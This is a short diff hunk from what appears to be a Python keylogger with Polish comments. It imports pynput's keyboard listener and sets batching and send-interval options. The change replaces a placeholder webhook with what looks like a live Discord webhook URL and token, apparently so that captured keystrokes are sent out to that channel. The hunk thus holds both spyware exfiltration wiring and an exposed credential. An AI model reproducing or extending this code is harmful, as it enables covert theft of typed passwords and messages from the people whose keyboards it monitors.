@@ -11,7 +11,7 @@ from pynput import keyboard
 from datetime import datetime
 
 # Konfiguracja
-WEBHOOK_URL = "https://example.com/webhook"
+WEBHOOK_URL = "https://discord.com/api/webhooks/1360942792540684438/8GkVbhnI8fPO6c8yeYN59KLuNAvCem_-50Bef334UkPn_gMrYMA0DWd3RxyliUPq6R8L"
 MAX_MESSAGE_LENGTH = 1900
 SEND_INTERVAL = 10
 MAX_ENTRIES_PER_MESSAGE = 50
